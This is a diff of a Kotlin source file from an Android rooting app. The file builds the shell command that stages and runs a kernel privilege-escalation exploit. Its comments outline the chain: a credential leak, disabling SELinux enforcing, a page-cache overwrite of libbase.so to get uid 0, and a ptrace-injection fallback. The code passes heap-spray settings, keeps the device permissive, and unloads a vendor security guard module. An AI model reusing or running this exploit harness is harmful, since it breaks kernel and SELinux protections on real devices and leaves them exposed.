@@ -8,15 +8,21 @@ import com.uhidroot.app.domain.model.ToolSettings
 /**
  * 纯函数命令拼装：不碰 Android，可脱离设备做单元测试。
  *
+ * 新执行链（CVE-2026-143204 + CVE-2026-145930）：
+ *  1. UAR（RebirthRoot）完成 Stage A/B：KASLR/cred 泄露 → 清 CAP 与 SELinux enforcing；
+ *  2. Dirty Wrap 通过 kTLS 页缓存写改 `/system/lib64/libbase.so`，在 init 域拿到 uid 0
+ *     并执行交接脚本；失败时回退到 RebirthRoot 的 ptrace 注入 root_payload；
+ *  3. 拿到 uid 0 后执行 late-load.sh（卸载 guard → ksud late-load → su 就绪）。
+ *
  * 纪律：
  *  - 所有路径与包名都过单引号转义（[quote]），包名另有白名单校验；
  *  - 前置拷贝全部用 &&，失败即中止，绝不带着旧 tool 继续跑；
  *  - 保留 ./tool 的真实退出码并原样向上传递，不再被末尾 echo 覆盖为 0；
  *  - 安全模式在 ./tool 结束后直接退出，不拉起管理器、不等 su、不软重启。
  */
-object Cve99491Command {
+object UarCommand {
 
-    const val WORK_DIR = "/data/local/tmp/cve99491"
+    const val WORK_DIR = "/data/local/tmp/uhidroot"
     const val DEFAULT_MANAGER = "me.weishu.kernelsu"
 
     private val PACKAGE_NAME = Regex("^[A-Za-z0-9._]+$")
@@ -47,85 +53,69 @@ object Cve99491Command {
 
         val sb = StringBuilder(1_024)
         sb.append("mkdir -p ").append(w).append(" || { echo \"[fail] mkdir\"; exit 1; }")
-        /* 上一次失败可能留下"驻留 holder"进程（abort_armed_and_park 故意让它活着占住槽位）。
-         * 它映射着 <workDir>/tool，直接 cp 会得到 Text file busy (ETXTBSY)。
-         * 只做 unlink（rm -f）：路径消失后 cp 会创建新 inode，驻留进程继续用旧 inode。
-         * 千万不要 kill 那个驻留进程——它占着内核侧仍被引用的槽位，杀掉会踩到悬空指针（实测导致内核 panic）。 */
-        /* profile.json 不 rm：后面的 cp -f 会覆盖，失败时 && 链也会中止。 */
-        sb.append("; rm -f ").append(w).append("/tool ").append(w).append("/late-load.sh")
-        /* late-load 成功加载时会自己重启 manager（ksud late-load 的 Restarting KernelSU Manager）；
-         * 用 manager-started 标记避免外层再 monkey 一次造成“已跳转后又刷新/二跳”。 */
+        /* 上一次失败可能留下驻留 holder 进程（占住内核侧槽位）。它映射着 <workDir>/tool，
+         * 直接 cp 会 ETXTBSY。只做 unlink：路径消失后 cp 创建新 inode，驻留进程继续用旧 inode。
+         * 不要 kill 驻留进程——踩悬空指针会导致内核 panic。 */
+        sb.append("; rm -f ").append(w).append("/tool ").append(w).append("/late-load.sh ")
+            .append(w).append("/root_payload")
         sb.append("; rm -f ").append(w).append("/late-load.txt.manager-started")
-        /* 持久化标定档：某次跑出离谱深度（如 3136）后会被后续每次运行读入，
-         * 把喷发量放大到不可控，导致"越跑越失败"且重启/重装都不恢复。 */
         sb.append("; rm -f ").append(w).append("/reclaim-calib")
-        /* ksud 临时副本（单 mktemp 文件）在 /data/local/tmp/uhidroot-ksud.*；正常路径会自删，
-         * 历史上有漏——每次运行前兜底清一次（best-effort，不能打断 && stage 链）。 */
+        sb.append("; rm -f ").append(w).append("/ROOTED_FLAG ").append(w).append("/.dw_fired")
         sb.append("; rm -rf /data/local/tmp/uhidroot-ksud.* /data/local/tmp/ksud.* 2>/dev/null || true")
         sb.append(" && cp ").append(b).append("/tool ").append(w).append("/tool")
         sb.append(" && cp ").append(b).append("/profile.json ").append(w).append("/profile.json")
         sb.append(" && cp ").append(b).append("/late-load.sh ").append(w).append("/late-load.sh")
-        sb.append(" && chmod 755 ").append(w).append("/tool ").append(w).append("/late-load.sh")
+        sb.append(" && cp ").append(b).append("/root_payload ").append(w).append("/root_payload")
+        sb.append(" && chmod 755 ").append(w).append("/tool ").append(w).append("/late-load.sh ")
+            .append(w).append("/root_payload")
         sb.append(" && cd ").append(w)
         sb.append(" || { echo \"[fail] stage\"; exit 1; }")
-        /* 运行 tool 前再确认暂存文件可执行/可读，失败即退出，不启动看门狗也不在错误 cwd 运行。 */
-        sb.append(" ; [ -x ").append(w).append("/tool ] && [ -r ").append(w).append("/profile.json ] && [ -r ").append(w).append("/late-load.sh ]")
+        sb.append(" ; [ -x ").append(w).append("/tool ] && [ -r ").append(w)
+            .append("/profile.json ] && [ -r ").append(w).append("/late-load.sh ] && [ -r ")
+            .append(w).append("/root_payload ]")
         sb.append(" || { echo \"[fail] stage files missing or unreadable\"; exit 1; }")
-        /* 内核面包屑：硬复位后 last_kmsg/minidump 里能看到最后一条，弥补 tool.log 被复位截断。
-         * /dev/kmsg 在 shell 域常被 SELinux 拒绝（2>/dev/null 吞掉即可），permissive 后通常可写。 */
-        sb.append(" ; { echo \"CVE99491 run-start\" > /dev/kmsg; } 2>/dev/null")
+        sb.append(" ; { echo \"UHIDROOT run-start\" > /dev/kmsg; } 2>/dev/null")
         sb.append(" ; ( n=0; while [ \$n -lt 40 ]; do sleep 3; n=\$((n+3)); ")
-        sb.append("echo \"CVE99491 alive \${n}s\" > /dev/kmsg 2>/dev/null; done ) >/dev/null 2>&1 & ")
-        /* pid 文件放 workdir 而不是 /tmp：/data/local/tmp 是 shell 可写的共享目录，
-         * 别的进程可以覆盖这个 pid，随后 kill $(cat ...) 会杀掉别人的进程。 */
+        sb.append("echo \"UHIDROOT alive \${n}s\" > /dev/kmsg 2>/dev/null; done ) >/dev/null 2>&1 & ")
         sb.append("echo \$! > ").append(w).append("/watchdog.pid")
-        sb.append(" ; CVE99491_SPRAY_UDP=1 CVE99491_KEEP_PERMISSIVE=1")
-        sb.append(" MGR_PKG=").append(quote(manager))
-        /* 运行指纹：带进 tool.log 首行（版本 + 配置档 sha8）。没有它时，
-         * 现场只能靠 panic 时间硬推 boot↔运行 的对应关系，归因无法闭环。 */
-        sb.append(" CVE99491_RUNMETA=\"ver=")
+        sb.append(" ; UHIDROOT_SPRAY_UDP=1 UHIDROOT_KEEP_PERMISSIVE=1")
+        sb.append(" UHIDROOT_MGR_PKG=").append(quote(manager))
+        sb.append(" UHIDROOT_ROOT_PAYLOAD=").append(quote(workDir + "/root_payload"))
+        sb.append(" UHIDROOT_MARKER_PATH=").append(quote(workDir + "/ROOTED_FLAG"))
+        sb.append(" UHIDROOT_RUNMETA=\"ver=")
             .append(BuildConfig.VERSION_NAME)
             .append("(")
             .append(BuildConfig.VERSION_CODE)
             .append(") prof=\$(sha256sum profile.json 2>/dev/null | cut -c1-8)\"")
         if (settings.safeMode) {
-            sb.append(" CVE99491_SHELL_CMD=").append(quote("id; getenforce"))
+            sb.append(" UHIDROOT_SHELL_CMD=").append(quote("id; getenforce"))
         } else {
-            sb.append(" CVE99491_SHELL_CMD=").append(quote("OUT=" + quote(workDir + "/late-load.txt") + " sh " + workDir + "/late-load.sh"))
+            sb.append(" UHIDROOT_SHELL_CMD=").append(quote("OUT=" + quote(workDir + "/late-load.txt") + " sh " + workDir + "/late-load.sh"))
         }
-        /* 真正的执行入口：模式固定为 real_cred。 */
-        sb.append(" ./tool --mode=real_cred --force-fire")
+        sb.append(" ./tool --mode=combined --force-fire")
         sb.append(" --spray ").append(spray)
         sb.append(" --spread ").append(spread).append(' ').append(window)
-        /* 绑核：默认落在最高频簇的大核（见 CpuTopology），可被参数覆盖。 */
         if (settings.cpu >= 0) sb.append(" --cpu ").append(settings.cpu)
         sb.append(" --profile ./profile.json")
-        /* tool 的 workdir 必须与 App 的 workDir 一致：PARKED/DISARMED/tool.log/reclaim-calib 都按它落盘。 */
         sb.append(" --workdir ").append(w)
+        sb.append(" --root-method combined")
         sb.append("; rc=\$?; echo \"[done] tool rc=\$rc\"; ")
         sb.append("wp=\$(cat ").append(w).append("/watchdog.pid 2>/dev/null); ")
         sb.append("case \"\$wp\" in ''|*[!0-9]*) ;; *) kill \"\$wp\" 2>/dev/null ;; esac; ")
         sb.append("rm -f ").append(w).append("/watchdog.pid 2>/dev/null; ")
-        /* 收尾：Shizuku 的 uid2000 shell 对 /data/local/tmp 有写权限，可 unlink 该文件；*/
-        /* enforcing 后的 uid0 shell 域做不到，所以在这里由外层 shell 当次清掉。 */
         sb.append("rm -rf /data/local/tmp/uhidroot-ksud.* /data/local/tmp/ksud.* 2>/dev/null || true; ")
-        sb.append("{ echo \"CVE99491 tool-exit rc=\$rc\" > /dev/kmsg; } 2>/dev/null; ")
-        /* SELinux 自检：读取 tool.log / late-load.txt 里的真实状态，而不是外层 shell 的 attr/current。
-         * tool.log 按最后一个 "run ts=" 标记截取本次运行，避免 append-only 日志里的旧失败污染本次判断。 */
+        sb.append("{ echo \"UHIDROOT tool-exit rc=\$rc\" > /dev/kmsg; } 2>/dev/null; ")
         sb.append("ctx=\$(cat /proc/self/attr/current 2>/dev/null); ")
         sb.append("se=\$(cat /sys/fs/selinux/enforce 2>/dev/null); ")
         sb.append("echo \"[sel] enforce=\${se:-?} ctx=\${ctx:-?}\"; warn=0; ")
-        /* 成功路径恒设 CVE99491_KEEP_PERMISSIVE=1：late-load 需要 permissive 窗口，
-         * 所以跑完设备就是 Permissive，重启才恢复 Enforcing。此前 UI 从未告知，
-         * 用户看到 getenforce=Permissive 会以为是提权失败或系统异常。 */
         sb.append("if [ \"\${se:-1}\" = 0 ]; then ")
-        sb.append("echo \"[i] SELinux 当前为 Permissive（late-load 需要，重启后恢复 Enforcing）\"; fi; ")
+        sb.append("echo \"[i] SELinux 当前为 Permissive（UAR + late-load 需要，重启后恢复 Enforcing）\"; fi; ")
         sb.append("tlog=").append(w).append("/tool.log; ")
         sb.append("if [ -r \"\$tlog\" ]; then ")
         sb.append("rs=\$(grep -a -n 'run ts=' \"\$tlog\" 2>/dev/null | tail -1 | cut -d: -f1); ")
         sb.append("[ -n \"\$rs\" ] || rs=1; ")
-        sb.append("if tail -n +\"\$rs\" \"\$tlog\" 2>/dev/null | grep -qE 'initialized still 0|head restore failed|head restore missed|enforcing left 0|enforcing left at 0'; then ")
-        sb.append("echo \"[warn] SELinux 上下文异常：tool.log 记录 initialized=0 或策略头恢复失败，请立即重启手机，否则系统会逐渐卡死\"; warn=1; ")
+        sb.append("if tail -n +\"\$rs\" \"\$tlog\" 2>/dev/null | grep -qE 'initialized still 0|head restore failed|head restore missed|enforcing left 0|enforcing left at 0|selinux restore failed'; then ")
+        sb.append("echo \"[warn] SELinux 上下文异常：tool.log 记录 enforcing/initialized 恢复失败，请立即重启手机，否则系统会逐渐卡死\"; warn=1; ")
         sb.append("elif tail -n +\"\$rs\" \"\$tlog\" 2>/dev/null | grep -q 'armed failure:'; then ")
         sb.append("echo \"[warn] SELinux 上下文异常：tool 以 armed failure 退出（详见 tool.log）；若系统异常请立即重启手机\"; warn=1; ")
         sb.append("fi; ")
@@ -140,21 +130,16 @@ object Cve99491Command {
             sb.append("*) echo \"[warn] SELinux 上下文异常（late-load.txt attr=\${llattr:-空}）：本 boot 的 selinux_state 可能未恢复(initialized=0)，请立即重启手机，否则系统会逐渐卡死\"; warn=1;; esac; ")
             sb.append("else echo \"[warn] SELinux 上下文异常：未找到 late-load.txt，无法确认提权后 SELinux 状态\"; warn=1; fi; ")
         }
-        /* 失败时可能留下"驻留 holder"（故意占住槽位）。它不该被杀（会踩悬空指针），
-         * 但也意味着这颗 boot 不能再跑：提示用户重启。 */
         sb.append("h=''; for p in \$(pidof tool 2>/dev/null); do ")
         sb.append("[ \"\$(readlink /proc/\$p/exe 2>/dev/null)\" = \"").append(workDir).append("/tool\" ] && h=\"\$h \$p\"; done; ")
         sb.append("if [ -n \"\$h\" ]; then echo \"[warn] 驻留进程仍在(\$h)：请重启手机后再试，不要直接重试\"; fi; ")
 
         sb.append("if [ \"\$rc\" -ne 0 ]; then echo \"[fail] exploit exited rc=\$rc\"; exit \"\$rc\"; fi; ")
-        /* 已上锁设备：guard 若没被 late-load.sh 卸掉，后续 ksud/管理器进程可能被杀。
-         * 这里把它变成可见的未达成项（退出码 4），而不是安静地"完成"。 */
         sb.append("if [ -d /sys/module/oplus_secure_guard_new ] || [ -d /sys/module/oplus_secure_guard ]; then ")
         sb.append("echo \"[warn] oplus_secure_guard 仍在（已上锁设备上可能杀掉后续进程）\"; warn=1; ")
         sb.append("else echo \"[done] guard 已卸载\"; fi; ")
 
         if (settings.safeMode) {
-            /* 安全模式同样可能遇到 guard 未卸掉：先把 warn 反映到退出码，再退出。 */
             sb.append("if [ \"\$warn\" -ne 0 ]; then echo \"[warn] safe mode: 完成但存在未达成项\"; exit 4; fi; ")
             sb.append("echo \"[done] safe mode: manager handover skipped\"; exit 0")
             return sb.toString()
@@ -172,11 +157,6 @@ object Cve99491Command {
         sb.append("if [ -x /system/bin/su ]; then echo \"[done] su ready\"; ")
         sb.append("else echo \"[warn] su 未就绪：若管理器里开启了「限制 shell」(shell_su_adb_only)，可能是误报\"; warn=1; fi; ")
         if (settings.softReboot) {
-            /* 软重启必须在 su 域里做：shell 域既 stat 不到 /data/adb，也写不了 ctl.*。
-             * 回归教训：曾把固定的 `su -c '/data/adb/ksu/bin/ksud soft-reboot'` 换成
-             * "先以 shell 身份探测 ksud 路径"，而 shell 对 /data/adb 无权限 → K 永远为空，
-             * 于是每次都退到 setprop 分支，表现为"自动软重启失效"。现在按基线写法来：
-             * 固定路径交给 su 执行，失败再退 setprop。 */
             sb.append("if [ -x /system/bin/su ]; then ")
             sb.append("sbrc=127; K=''; ")
             sb.append("for c in /data/adb/ksu/bin/ksud /data/adb/ksud; do ")
@@ -190,8 +170,6 @@ object Cve99491Command {
             sb.append("fi; ")
         }
         sb.append("echo \"[done] soft-reboot requested=").append(settings.softReboot).append("\"; ")
-        /* 退出码不再无条件 0：任一可达性目标未达成（模块未加载 / su 未就绪 / 软重启全失败）
-         * 都以 4 退出，避免 App 显示"完成"而实际没达到效果。 */
         sb.append("if [ \"\$warn\" -ne 0 ]; then echo \"[warn] 完成但仍有未达成项（退出码=4）\"; exit 4; fi; ")
         sb.append("exit 0")
         return sb.toString()
